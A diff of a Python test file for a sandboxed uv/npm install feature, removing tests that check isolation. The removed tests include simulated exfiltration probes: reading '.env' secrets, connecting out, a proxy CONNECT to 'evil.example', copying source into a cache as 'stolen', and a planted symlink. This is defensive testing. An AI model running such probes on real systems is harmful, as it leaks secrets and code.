@@ -1,6 +1,6 @@
-"""Package installs for the sandbox only: which commands qualify, what the
-download step can see and reach, and that your own folders don't change.
-Runs the real uv and npm against a fake registry on localhost."""
+"""Package installs for the box: which commands qualify and what the
+download step can reach. The installs themselves are in test_workshop.py,
+with the real uv and npm and the fake registry below."""
 
 import base64
 import hashlib
@@ -11,19 +11,14 @@ import shutil
 import socket
 import ssl
 import subprocess
-import sys
 import tarfile
 import threading
 import zipfile
 
 import pytest
 
-from twinloop import installs, sandbox
-from twinloop.gate import PermissionGate
-from twinloop.policy import Verdict, decide
-from twinloop.rules import Rules, RulesError, parse_rules
+from twinloop import installs
 
-needs_box = pytest.mark.skipif(not sandbox.available(), reason="bubblewrap/overlay not usable here")
 needs_uv = pytest.mark.skipif(not shutil.which("uv"), reason="uv not installed")
 needs_npm = pytest.mark.skipif(not shutil.which("npm"), reason="npm not installed")
 
@@ -46,9 +41,8 @@ def proj(tmp_path):
     "uv lock", "uv sync --group test", "uv pip install demo-pkg", "uv pip install -r requirements.txt",
     "npm install", "npm i left-demo", "npm install -D @types/node typescript@^5", "npm ci",
 ])
-def test_plain_installs_run_without_asking_in_the_sandbox(proj, cmd):
-    d = decide("Bash", {"command": cmd}, proj, Rules())
-    assert d.verdict is Verdict.ALLOW and d.sandbox and d.reason == installs.REASON
+def test_plain_installs_are_planned(proj, cmd):
+    assert installs.plan(cmd, proj)
 
 
 @pytest.mark.parametrize("cmd", [
@@ -73,8 +67,6 @@ def test_plain_installs_run_without_asking_in_the_sandbox(proj, cmd):
 def test_anything_else_is_not_planned(proj, cmd):
     (proj / ".env").write_text("K=1")
     assert installs.plan(cmd, proj) is None
-    d = decide("Bash", {"command": cmd}, proj, Rules())
-    assert d.verdict is not Verdict.ALLOW or (d.sandbox and d.reason != installs.REASON)
 
 
 def test_needs_a_real_package_list(proj, tmp_path):
@@ -88,34 +80,6 @@ def test_needs_a_real_package_list(proj, tmp_path):
     assert installs.plan("npm ci", proj)["files"] == ["package.json"]
 
 
-def test_settings_and_rules(proj):
-    def v(**perms):
-        return decide("Bash", {"command": "npm install x"}, proj, parse_rules(perms, "t")).verdict
-
-    assert v() is Verdict.ALLOW
-    assert v(installs="ask") is Verdict.ASK and v(sandbox="off") is Verdict.ASK and v(shell="ask") is Verdict.ASK
-    assert v(ask=["Bash(npm install*)"]) is Verdict.ASK and v(deny=["Bash(npm *)"]) is Verdict.DENY
-    with pytest.raises(RulesError):
-        parse_rules({"installs": "yes"}, "t")
-    assert Rules().merged(parse_rules({"installs": "ask"}, "p")).installs == "ask"
-
-
-async def test_only_a_policy_allow_downloads(proj, log):
-    """`s` promises no network, so it must not download anything."""
-    async def answer(ev):
-        ev.approve(sandbox=True)
-
-    seen = []
-    real = sandbox.wrap
-    for rules in (Rules(), parse_rules({"ask": ["Bash(npm install*)"]}, "t")):
-        g = PermissionGate(proj, log, rules=rules, sandbox_available=lambda: True)
-        inp = {"command": "npm install x"}
-        res = await g.check("t", "Bash", inp, answer)
-        assert res.allowed and res.sandbox
-        with pytest.MonkeyPatch.context() as m:
-            m.setattr(sandbox, "wrap", lambda *a, **kw: seen.append(kw["fetch"]) or real(*a, **kw))
-            g.runnable_input("Bash", inp, res, "t")
-    assert seen[0] and seen[1] is None
 
 
 # -- the proxy --------------------------------------------------------------------------
@@ -289,146 +253,4 @@ def registry(tmp_path_factory):
     srv.shutdown()
 
 
-def execute(cmd, proj, registry=None):
-    """As the gate would run it, with the registry's address swapped."""
-    fetch = installs.plan(cmd, proj)
-    if fetch and registry:
-        ca, port, _ = registry
-        shutil.copy(ca, proj / "ca.crt")
-        fetch["files"] = [*fetch["files"], "ca.crt"]
-        fetch["hosts"] = {h: ["127.0.0.1", port] for h in fetch["hosts"]}
-        fetch["env"] = {"SSL_CERT_FILE": "ca.crt", "NODE_EXTRA_CA_CERTS": "ca.crt"}
-    r = subprocess.run(sandbox.wrap(cmd, proj, fetch=fetch), shell=True, executable="/bin/bash", capture_output=True,
-                       text=True, timeout=100, cwd=proj)
-    (proj / "ca.crt").unlink(missing_ok=True)
-    return r.returncode, r.stdout + r.stderr
 
-
-@needs_box
-@needs_uv
-def test_uv_add_then_use_it(proj, registry):
-    rc, out = execute("uv add demo-pkg", proj, registry)
-    assert rc == 0, out
-    assert "demo-pkg" in (proj / "pyproject.toml").read_text() and (proj / "uv.lock").exists()
-    assert not (proj / ".venv").exists()  # your folder: untouched
-    assert ".venv" not in out.replace("Creating virtual environment at: .venv", "")
-    rc, out = execute("uv run python -c 'import demo_pkg; print(demo_pkg.VALUE)'", proj)  # a later command, offline
-    assert rc == 0 and "42" in out, out
-    rc, out = execute(".venv/bin/python -c 'import demo_pkg; print(demo_pkg.VALUE)'", proj)
-    assert rc == 0 and "42" in out, out
-
-
-@needs_box
-@needs_uv
-def test_uv_pip_install_into_a_copy_of_your_venv(proj, registry):
-    subprocess.run(["uv", "venv", "-q", "--offline", "--python", sys.executable, str(proj / ".venv")], check=True)
-    before = sorted(str(p) for p in (proj / ".venv").rglob("*"))
-    rc, out = execute("uv pip install -r requirements.txt", proj, registry)
-    assert rc == 0, out
-    assert "42" in execute(".venv/bin/python -c 'import demo_pkg; print(demo_pkg.VALUE)'", proj)[1]
-    assert sorted(str(p) for p in (proj / ".venv").rglob("*")) == before
-    # You change your own .venv: the sandbox goes back to using that one.
-    (proj / ".venv" / "pyvenv.cfg").touch()
-    rc, out = execute(".venv/bin/python -c 'import demo_pkg'", proj)
-    assert rc != 0 and "changed" in out
-
-
-@needs_box
-@needs_npm
-def test_npm_install_runs_scripts_without_network_or_your_folder(proj, registry):
-    rc, out = execute("npm install left-demo", proj, registry)
-    assert rc == 0, out
-    assert "left-demo" in (proj / "package.json").read_text() and not (proj / "node_modules").exists()
-    assert "42" in execute("node -e \"console.log(require('left-demo'))\"", proj)[1]
-    # The install script ran in the install step (it saw the project), offline.
-    out = execute("cat node_modules/left-demo/ran.txt node_modules/left-demo/net.txt", proj)[1]
-    assert "saw source: true" in out and ("ENETUNREACH" in out or "EHOSTUNREACH" in out), out
-    rc, out = execute("npm ci", proj, registry)
-    assert rc == 0, out
-    assert "42" in execute("node -e \"console.log(require('left-demo'))\"", proj)[1]
-
-
-@needs_box
-def test_a_missing_package_says_what_to_do(proj, registry):
-    rc, out = execute("npm install not-there", proj, registry)
-    assert rc != 0 and "TWINLOOP_OUTSIDE=1" in out
-    assert "not-there" not in (proj / "package.json").read_text()
-
-
-@needs_box
-def test_the_download_step_sees_only_the_package_lists(proj, registry):
-    """Even if something ran in it: no source, no secrets, no other way out."""
-    (proj / ".env").write_text("KEY=hunter2")
-    fetch = installs.plan("uv sync", proj)
-    probe = ("import os, socket\n"
-             "print('files', sorted(os.listdir('.')))\n"
-             "print('leaks', [p for p in ('source.py', '.env', %r) if os.path.exists(p)])\n"
-             "print('tmp', os.listdir('/tmp'))\n"
-             "for a in (('1.1.1.1', 443), ('127.0.0.1', %d)):\n"
-             "    try: socket.create_connection(a, 3); print('REACHED', a)\n"
-             "    except OSError: print('no way to', a[0])\n"
-             "s = socket.create_connection(('127.0.0.1', int(os.environ['HTTPS_PROXY'].rsplit(':', 1)[1])))\n"
-             "s.sendall(b'CONNECT evil.example:443 HTTP/1.1\\r\\n\\r\\n'); print(s.recv(100))\n"
-             "raise SystemExit(5)\n") % (str(proj / "source.py"), registry[1])
-    fetch["steps"] = [[["/usr/bin/env", "python3", "-c", probe], True]]
-    r = subprocess.run(sandbox.wrap("echo INSTALLED", proj, fetch=fetch), shell=True, executable="/bin/bash",
-                       capture_output=True, text=True, timeout=60, cwd=proj)
-    out = r.stdout + r.stderr
-    assert r.returncode == 5 and "INSTALLED" not in out, out
-    assert "files ['pyproject.toml']" in out and "leaks []" in out and ("tmp []" in out or "tmp ['pytest-of-" in out)  # where the project is mounted
-    assert "REACHED" not in out and "403 Forbidden" in out
-    assert "blocked, only the package registry is reachable: evil.example" in out
-
-
-@needs_box
-def test_a_command_cannot_pass_anything_to_the_next_download(proj, registry):
-    """An install script could otherwise leave your code in the cache, and the
-    download step has a way out."""
-    assert execute("npm install left-demo", proj, registry)[0] == 0
-    rc, out = execute("cp source.py /run/twinloop/cache/stolen && cp source.py /run/twinloop/cache/npm/x && ls /run/twinloop/cache",
-                      proj)
-    assert rc == 0 and "stolen" in out  # writable, for as long as the command runs
-    cache = installs.tools_dir(sandbox.state_dir(), proj.resolve()) / "cache"
-    assert cache.is_dir() and not any(b"my code" in p.read_bytes() for p in cache.rglob("*") if p.is_file())
-
-
-@needs_box
-def test_a_hostile_copy_stays_in_the_sandbox(proj, registry, tmp_path):
-    """Links planted in the sandbox's own folder aren't followed outside it."""
-    victim = tmp_path / "victim"
-    victim.mkdir()
-    (victim / "f").write_text("keep")
-    (proj / "node_modules").mkdir()
-    assert execute("npm install left-demo", proj, registry)[0] == 0
-    execute(f"ln -s {victim} node_modules/link; chmod 000 node_modules/left-demo", proj)
-    (proj / "node_modules" / "mine").write_text("x")  # you change yours: the copy is deleted
-    rc, out = execute("ls node_modules", proj)
-    assert "mine" in out and "link" not in out and (victim / "f").read_text() == "keep"
-    left = installs.tools_dir(sandbox.state_dir(), proj.resolve())
-    assert not [p for p in left.iterdir() if p.name.startswith("node_modules")
-                and p.name != "node_modules.from"]
-
-
-@pytest.mark.live
-@needs_box
-@needs_uv
-def test_live_uv_add_from_the_real_registry(proj):
-    rc, out = execute("uv add iniconfig", proj)
-    assert rc == 0, out
-    assert "ok" in execute("uv run python -c 'import iniconfig; print(\"ok\")'", proj)[1]
-
-
-@pytest.mark.live
-@needs_box
-@needs_npm
-def test_live_npm_install_from_the_real_registry(proj):
-    rc, out = execute("npm install is-number", proj)
-    assert rc == 0, out
-    assert "true" in execute("node -e \"console.log(require('is-number')(5))\"", proj)[1]
-
-
-@needs_box
-def test_without_an_install_nothing_changes(proj, tmp_path):
-    rc, out = execute("ls -a", proj)
-    assert rc == 0 and ".venv" not in out and "node_modules" not in out
-    assert not (sandbox.state_dir() / "tools").exists()
